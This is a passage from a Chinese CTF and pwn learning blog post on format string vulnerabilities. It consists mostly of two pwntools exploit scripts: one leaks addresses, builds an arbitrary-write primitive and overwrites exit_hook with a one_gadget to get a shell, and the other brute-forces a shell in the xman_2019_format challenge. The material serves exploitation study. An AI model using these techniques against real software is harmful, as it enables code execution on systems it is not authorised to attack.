+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br><span class="line">60</span><br><span class="line">61</span><br><span class="line">62</span><br><span class="line">63</span><br><span class="line">64</span><br><span class="line">65</span><br><span class="line">66</span><br><span class="line">67</span><br><span class="line">68</span><br><span class="line">69</span><br><span class="line">70</span><br><span class="line">71</span><br><span class="line">72</span><br><span class="line">73</span><br><span class="line">74</span><br><span class="line">75</span><br><span class="line">76</span><br><span class="line">77</span><br><span class="line">78</span><br><span class="line">79</span><br><span class="line">80</span><br><span class="line">81</span><br><span class="line">82</span><br><span class="line">83</span><br><span class="line">84</span><br><span class="line">85</span><br><span class="line">86</span><br><span class="line">87</span><br><span class="line">88</span><br><span class="line">89</span><br><span class="line">90</span><br><span class="line">91</span><br><span class="line">92</span><br><span class="line">93</span><br><span class="line">94</span><br><span class="line">95</span><br><span class="line">96</span><br><span class="line">97</span><br><span class="line">98</span><br><span class="line">99</span><br><span class="line">100</span><br><span class="line">101</span><br><span class="line">102</span><br><span class="line">103</span><br><span class="line">104</span><br><span class="line">105</span><br><span class="line">106</span><br><span class="line">107</span><br><span class="line">108</span><br><span class="line">109</span><br><span class="line">110</span><br><span class="line">111</span><br><span class="line">112</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">from</span> pwn <span class="keyword">import</span> *</span><br><span class="line"></span><br><span class="line">  </span><br><span class="line"></span><br><span class="line">elf = ELF(<span class="string">&quot;./test&quot;</span>)</span><br><span class="line"></span><br><span class="line">libc = ELF(<span class="string">&quot;/home/baiguqing/Desktop/glibc-all-in-one/libs/2.31-0ubuntu9_amd64/libc.so.6&quot;</span>)</span><br><span class="line"></span><br><span class="line">context.arch=elf.arch</span><br><span class="line"></span><br><span class="line">context.os=elf.os</span><br><span class="line"></span><br><span class="line">context.terminal = [<span class="string">&#x27;tmux&#x27;</span>,<span class="string">&#x27;splitw&#x27;</span>,<span class="string">&#x27;-h&#x27;</span>]</span><br><span class="line"></span><br><span class="line">context.log_level = <span class="string">&#x27;debug&#x27;</span></span><br><span class="line"></span><br><span class="line">  </span><br><span class="line"></span><br><span class="line">p = process(<span class="string">&quot;./test&quot;</span>)</span><br><span class="line"></span><br><span class="line">  </span><br><span class="line">  </span><br><span class="line"></span><br><span class="line">p.sendafter(<span class="string">&quot;please input:\n&quot;</span>,<span class="string">&quot;%p%5$p%7$p%9$p&quot;</span>)</span><br><span class="line"></span><br><span class="line">elf.address = <span class="built_in">int</span>(p.recv(<span class="number">14</span>),<span class="number">16</span>) - <span class="number">0x2012</span></span><br><span class="line"></span><br><span class="line">info(<span class="string">&quot;elf base: &quot;</span> + <span class="built_in">hex</span>(elf.address))</span><br><span class="line"></span><br><span class="line">ld_address = <span class="built_in">int</span>(p.recv(<span class="number">14</span>),<span class="number">16</span>) - <span class="number">0x11d50</span></span><br><span class="line"></span><br><span class="line">info(<span class="string">&quot;ld base: &quot;</span> + <span class="built_in">hex</span>(ld_address))</span><br><span class="line"></span><br><span class="line">libc.address = <span class="built_in">int</span>(p.recv(<span class="number">14</span>),<span class="number">16</span>) - <span class="number">0x270b3</span></span><br><span class="line"></span><br><span class="line">info(<span class="string">&quot;libc address: &quot;</span> + <span class="built_in">hex</span>(libc.address))</span><br><span class="line"></span><br><span class="line">stack_address = <span class="built_in">int</span>(p.recv(<span class="number">14</span>),<span class="number">16</span>) - <span class="number">0xf8</span></span><br><span class="line"></span><br><span class="line">info(<span class="string">&quot;stack address: &quot;</span> + <span class="built_in">hex</span>(stack_address))</span><br><span class="line"></span><br><span class="line">  </span><br><span class="line"></span><br><span class="line">one_gadget = libc.address + [<span class="number">0xe6aee</span>,<span class="number">0xe6af1</span>,<span class="number">0xe6af4</span>][<span class="number">0</span>]</span><br><span class="line"></span><br><span class="line">exit_hook = ld_address + <span class="number">0x2ef70</span></span><br><span class="line"></span><br><span class="line">info(<span class="string">&quot;one_gadget: &quot;</span> + <span class="built_in">hex</span>(one_gadget))</span><br><span class="line"></span><br><span class="line">info(<span class="string">&quot;exit_hook: &quot;</span> + <span class="built_in">hex</span>(exit_hook))</span><br><span class="line"></span><br><span class="line">gdb.attach(p,<span class="string">&quot;b *$rebase(0x123e)\nc&quot;</span>)</span><br><span class="line"></span><br><span class="line">pause()</span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">arbitrary_offset_write</span>(<span class="params">offset, value</span>):</span><br><span class="line"></span><br><span class="line">    info(<span class="string">&quot;arbitrary_offset_write: &quot;</span> + <span class="built_in">hex</span>(offset) + <span class="string">&quot; -&gt; &quot;</span> + <span class="built_in">hex</span>(value))</span><br><span class="line"></span><br><span class="line">    <span class="keyword">assert</span> <span class="number">0</span> &lt;= (stack_address + offset) &amp; <span class="number">0xffff</span> &lt; <span class="number">0x10000</span> <span class="keyword">and</span> <span class="number">0</span> &lt;= value&lt; <span class="number">0x10000</span></span><br><span class="line"></span><br><span class="line">    <span class="keyword">if</span> (stack_address + offset) &amp; <span class="number">0xffff</span> == <span class="number">0</span>:</span><br><span class="line"></span><br><span class="line">        p.sendafter(<span class="string">&quot;please input:\n&quot;</span>,<span class="string">&quot;%9$hn&quot;</span>)</span><br><span class="line"></span><br><span class="line">    <span class="keyword">else</span>:</span><br><span class="line"></span><br><span class="line">        p.sendafter(<span class="string">&quot;please input:\n&quot;</span>,<span class="string">&quot;%&#123;&#125;c%9$hn&quot;</span>.<span class="built_in">format</span>((stack_address + offset) &amp; <span class="number">0xffff</span>))</span><br><span class="line"></span><br><span class="line">    <span class="keyword">if</span> value == <span class="number">0</span>:</span><br><span class="line"></span><br><span class="line">        p.sendafter(<span class="string">&quot;please input:\n&quot;</span>,<span class="string">&quot;%37$hn&quot;</span>)</span><br><span class="line"></span><br><span class="line">    <span class="keyword">else</span>:</span><br><span class="line"></span><br><span class="line">        p.sendafter(<span class="string">&quot;please input:\n&quot;</span>,<span class="string">&quot;%&#123;&#125;c%37$hn&quot;</span>.<span class="built_in">format</span>(value))</span><br><span class="line"></span><br><span class="line">  </span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">arbitrary_address_write</span>(<span class="params">address, value</span>):</span><br><span class="line"></span><br><span class="line">    <span class="keyword">assert</span> address &lt; <span class="number">0x10000000000000000</span> <span class="keyword">and</span> value &lt; <span class="number">0x10000</span></span><br><span class="line"></span><br><span class="line">    arbitrary_offset_write(<span class="number">0x50</span>, address &gt;&gt; <span class="number">0</span> * <span class="number">16</span> &amp; <span class="number">0xFFFF</span>)</span><br><span class="line"></span><br><span class="line">    arbitrary_offset_write(<span class="number">0x52</span>, address &gt;&gt; <span class="number">1</span> * <span class="number">16</span> &amp; <span class="number">0xFFFF</span>)</span><br><span class="line"></span><br><span class="line">    arbitrary_offset_write(<span class="number">0x54</span>, address &gt;&gt; <span class="number">2</span> * <span class="number">16</span> &amp; <span class="number">0xFFFF</span>)</span><br><span class="line"></span><br><span class="line">    arbitrary_offset_write(<span class="number">0x56</span>, address &gt;&gt; <span class="number">3</span> * <span class="number">16</span> &amp; <span class="number">0xFFFF</span>)</span><br><span class="line"></span><br><span class="line">    <span class="keyword">if</span> value == <span class="number">0</span>:</span><br><span class="line"></span><br><span class="line">        p.sendafter(<span class="string">&quot;please input:\n&quot;</span>, <span class="string">&quot;%16$hn&quot;</span>)</span><br><span class="line"></span><br><span class="line">    <span class="keyword">else</span>:</span><br><span class="line"></span><br><span class="line">        p.sendafter(<span class="string">&quot;please input:\n&quot;</span>, <span class="string">&quot;%&#123;&#125;c%16$hn&quot;</span>.<span class="built_in">format</span>(value))</span><br><span class="line"></span><br><span class="line">  </span><br><span class="line"></span><br><span class="line">arbitrary_address_write(exit_hook, one_gadget &amp; <span class="number">0xffff</span>)</span><br><span class="line"></span><br><span class="line">arbitrary_address_write(exit_hook + <span class="number">2</span>, one_gadget &gt;&gt; <span class="number">16</span> &amp; <span class="number">0xffff</span>)</span><br><span class="line"></span><br><span class="line">p.sendafter(<span class="string">&quot;please input:\n&quot;</span>,<span class="string">&quot;exit\x00&quot;</span>)</span><br><span class="line"></span><br><span class="line">  </span><br><span class="line">  </span><br><span class="line"></span><br><span class="line">p.interactive()</span><br><span class="line"></span><br></pre></td></tr></table></figure>
+<ul>
+<li>成功复现<strong>任意地址写原语</strong></li>
+</ul>
+<h3 id="示例：xman-2019-format"><a href="#示例：xman-2019-format" class="headerlink" title="示例：xman_2019_format"></a>示例：xman_2019_format</h3><figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">from</span> pwn <span class="keyword">import</span> *</span><br><span class="line"></span><br><span class="line">  </span><br><span class="line"></span><br><span class="line">elf = ELF(<span class="string">&quot;./xman_2019_format&quot;</span>)</span><br><span class="line"></span><br><span class="line">libc = ELF(<span class="string">&quot;/home/baiguqing/Desktop/glibc-all-in-one/libs/2.31-0ubuntu9_amd64/libc.so.6&quot;</span>)</span><br><span class="line"></span><br><span class="line">context.arch=elf.arch</span><br><span class="line"></span><br><span class="line">context.os=elf.os</span><br><span class="line"></span><br><span class="line">context.terminal = [<span class="string">&#x27;tmux&#x27;</span>,<span class="string">&#x27;splitw&#x27;</span>,<span class="string">&#x27;-h&#x27;</span>]</span><br><span class="line"></span><br><span class="line">context.log_level = <span class="string">&#x27;debug&#x27;</span></span><br><span class="line"></span><br><span class="line">  </span><br><span class="line">  </span><br><span class="line">  </span><br><span class="line"></span><br><span class="line"><span class="comment"># gdb.attach(p,&quot;b *0x8048606\nb *0x80485F6\nc&quot;)</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># pause()</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># p.sendafter(&quot;...&quot;,&quot;aaa|bbb&quot;)</span></span><br><span class="line"></span><br><span class="line"><span class="keyword">while</span> <span class="literal">True</span>:</span><br><span class="line"></span><br><span class="line">    <span class="keyword">try</span>:</span><br><span class="line"></span><br><span class="line">        p = process([elf.path])</span><br><span class="line"></span><br><span class="line">        p.sendafter(<span class="string">&quot;...&quot;</span>,<span class="string">&quot;%&#123;&#125;c%10$hhn|%&#123;&#125;c%18$hn&quot;</span>.<span class="built_in">format</span>(<span class="number">0xcc</span>,<span class="number">0x85AB</span>))</span><br><span class="line"></span><br><span class="line">        p.sendline(<span class="string">&quot;ls&quot;</span>)</span><br><span class="line"></span><br><span class="line">        <span class="keyword">if</span> p.recvline_contains(<span class="string">&quot;exp&quot;</span>,timeout=<span class="number">1</span>):</span><br><span class="line"></span><br><span class="line">            p.interactive()</span><br><span class="line"></span><br><span class="line">    <span class="keyword">except</span> KeyboardInterrupt:</span><br><span class="line"></span><br><span class="line">        p.close()</span><br><span class="line"></span><br><span class="line">        exit(<span class="number">0</span>)</span><br><span class="line"></span><br><span class="line">    <span class="keyword">except</span>:</span><br><span class="line"></span><br><span class="line">        p.close()</span><br></pre></td></tr></table></figure>
+  </div>
+
+  
+  <div class="post-license" data-pagefind-ignore>
+    <p>由 GuQing 撰写，采用 <a href="https://creativecommons.org/licenses/by-nc/4.0/" target="_blank" rel="noopener noreferrer">CC BY-NC 4.0</a> 许可协议。</p>
+  </div>
+  
+
+  
+    
+    <section class="post-reading-route" data-post-navigation-controls hidden data-pagefind-ignore>
+      <fieldset class="post-reading-route-fieldset">
+        <legend class="post-reading-route-title">
+          <i class="bi bi-signpost-split" aria-hidden="true"></i>
+          <span>阅读线路</span>
+        </legend>
+
+        <div class="post-reading-route-layout">
+          <div>
+            <p class="post-reading-route-summary" data-reading-route-summary>沿“Linux_pwn_探索篇”连续阅读</p>
+            <p class="post-reading-route-hint">选择当前文章所属的标签或分类，并决定上下篇的排列顺序。</p>
+          </div>
+
+          <div class="post-reading-route-controls">
+            <label class="post-reading-route-field" data-reading-route-line-field>
+              <span>线路</span>
+              <select data-reading-route-line aria-describedby="reading-route-status">
+                
+                <optgroup label="按标签">
+                  
+                  <option value="t:Linux_pwn_探索篇" selected>Linux_pwn_探索篇</option>
+                  
+                </optgroup>
+                
+                
+                <optgroup label="按分类">
+                  
+                  <option value="c:Notes">Notes</option>
+                  
+                </optgroup>
+                
+                
+              </select>
+            </label>
+
+            <label class="post-reading-route-field">
+              <span>顺序</span>
+              <select data-reading-route-sort aria-describedby="reading-route-status">
+                
+                <option value="date-desc" selected>最新优先</option>
+                
+                <option value="date-asc">最早优先</option>
+                
+                <option value="title-asc">标题 A→Z</option>
+                
+                <option value="title-desc">标题 Z→A</option>
+                
+              </select>
+            </label>
+          </div>
+        </div>
+
+        <p class="post-reading-route-status" id="reading-route-status" data-reading-route-status aria-live="polite">Linux_pwn_探索篇 · 第 3 / 7 篇</p>
+      </fieldset>
+    </section>
+    
+
+    <div class="post-prev-next" id="post-navigation" data-post-navigation data-pagefind-ignore>
+      <div class="post-navigation-target previous" data-nav-target="previous" aria-disabled="false">
+        <a class="post-navigation-link" data-nav-link href="/2026/12/17/%E6%A0%88%E4%B8%8A%E9%80%BB%E8%BE%91%E6%BC%8F%E6%B4%9E/?line=t%3ALinux_pwn_%E6%8E%A2%E7%B4%A2%E7%AF%87&amp;sort=date-desc">
+          <span class="post-navigation-label"><i class="bi bi-arrow-left" aria-hidden="true"></i>上一篇</span>
+          <span class="post-navigation-title" data-nav-title>栈上逻辑漏洞</span>
+        </a>
+        <div class="post-navigation-boundary" data-nav-boundary hidden>
+          <span class="post-navigation-label"><i class="bi bi-dash-lg" aria-hidden="true"></i>上一篇</span>
+          <span data-nav-boundary-text>本线路已到起点</span>
+        </div>
+      </div>
+
+      <div class="post-navigation-target next" data-nav-target="next" aria-disabled="false">
+        <a class="post-navigation-link" data-nav-link href="/2026/11/25/TLS%E7%BB%93%E6%9E%84%E4%BD%93/?line=t%3ALinux_pwn_%E6%8E%A2%E7%B4%A2%E7%AF%87&amp;sort=date-desc">
+          <span class="post-navigation-label">下一篇<i class="bi bi-arrow-right" aria-hidden="true"></i></span>
+          <span class="post-navigation-title" data-nav-title>TLS结构体</span>
+        </a>
+        <div class="post-navigation-boundary" data-nav-boundary hidden>
+          <span class="post-navigation-label">下一篇<i class="bi bi-dash-lg" aria-hidden="true"></i></span>
+          <span data-nav-boundary-text>本线路已到终点</span>
+        </div>
+      </div>
+    </div>
+
+    
+    <script type="application/json" id="post-navigation-data">{"version":1,"defaultLine":"t:Linux_pwn_探索篇","defaultSort":"date-desc","contexts":[{"key":"t:Linux_pwn_探索篇","type":"tag","name":"Linux_pwn_探索篇","path":"tags/Linux-pwn-探索篇/","modes":{"date-desc":{"previous":{"title":"栈上逻辑漏洞","path":"2026/12/17/栈上逻辑漏洞/","date":"2026-12-16T16:00:00.000Z"},"next":{"title":"TLS结构体","path":"2026/11/25/TLS结构体/","date":"2026-11-24T16:00:00.000Z"},"position":3,"total":7},"date-asc":{"previous":{"title":"TLS结构体","path":"2026/11/25/TLS结构体/","date":"2026-11-24T16:00:00.000Z"},"next":{"title":"栈上逻辑漏洞","path":"2026/12/17/栈上逻辑漏洞/","date":"2026-12-16T16:00:00.000Z"},"position":5,"total":7},"title-asc":{"previous":{"title":"程序的编译、链接、装载","path":"2026/11/19/程序的编译、链接、装载/","date":"2026-11-18T16:00:00.000Z"},"next":{"title":"共享库","path":"2026/11/21/共享库/","date":"2026-11-20T16:00:00.000Z"},"position":2,"total":7},"title-desc":{"previous":{"title":"共享库","path":"2026/11/21/共享库/","date":"2026-11-20T16:00:00.000Z"},"next":{"title":"程序的编译、链接、装载","path":"2026/11/19/程序的编译、链接、装载/","date":"2026-11-18T16:00:00.000Z"},"position":6,"total":7}}},{"key":"c:Notes","type":"category","name":"Notes","path":"categories/Notes/","modes":{"date-desc":{"previous":{"title":"栈上逻辑漏洞","path":"2026/12/17/栈上逻辑漏洞/","date":"2026-12-16T16:00:00.000Z"},"next":{"title":"TLS结构体","path":"2026/11/25/TLS结构体/","date":"2026-11-24T16:00:00.000Z"},"position":3,"total":70},"date-asc":{"previous":{"title":"TLS结构体","path":"2026/11/25/TLS结构体/","date":"2026-11-24T16:00:00.000Z"},"next":{"title":"栈上逻辑漏洞","path":"2026/12/17/栈上逻辑漏洞/","date":"2026-12-16T16:00:00.000Z"},"position":68,"total":70},"title-asc":{"previous":{"title":"程序的编译、链接、装载","path":"2026/11/19/程序的编译、链接、装载/","date":"2026-11-18T16:00:00.000Z"},"next":{"title":"共享库","path":"2026/11/21/共享库/","date":"2026-11-20T16:00:00.000Z"},"position":58,"total":70},"title-desc":{"previous":{"title":"共享库","path":"2026/11/21/共享库/","date":"2026-11-20T16:00:00.000Z"},"next":{"title":"程序的编译、链接、装载","path":"2026/11/19/程序的编译、链接、装载/","date":"2026-11-18T16:00:00.000Z"},"position":13,"total":70}}}],"labels":{"allPosts":"全部文章","summary":"沿“{name}”连续阅读","position":"{name} · 第 {current} / {total} 篇","atStart":"已到本线路起点","atEnd":"已到本线路终点","onlyOne":"本线路只有这一篇","previousBoundary":"本线路已到起点","nextBoundary":"本线路已到终点","unavailable":"当前阅读线路不可用"}}</script>
+    
+  
+</article>
+
+
+    </main>
+
+    <footer class="site-footer" data-pagefind-ignore>
+  <div class="site-footer-inner">
+    <div class="site-footer-meta">
+      <span>&copy; 2026 GuQing</span>
+      <span aria-hidden="true">·</span>
+      
+      <a href="https://creativecommons.org/licenses/by-nc/4.0/" target="_blank" rel="noopener noreferrer">CC BY-NC 4.0</a>
+      
+    </div>
+
+    <div class="site-footer-links" role="navigation" aria-label="页脚链接">
+      <a href="/archives">归档</a>
+      <a href="/tree">关系树</a>
+      <a href="/friends">友链</a>
+      <a href="/About-Me">关于</a>
+    </div>
+  </div>
+</footer>
+
+
+    <script src="/js/paper.js"></script>
+    
+    
+    
+    
+    <script src="/js/content-fold.js"></script>
+    <script src="/js/mermaid-render.js"></script>
+    <script src="/js/math-render.js"></script>
+    <script src="/js/post-navigation.js"></script>
+    <script src="/js/lightbox.js"></script>
+    
+    
+    <script src="/js/search-modal.js"></script>
+    
+  </body>
+</html>
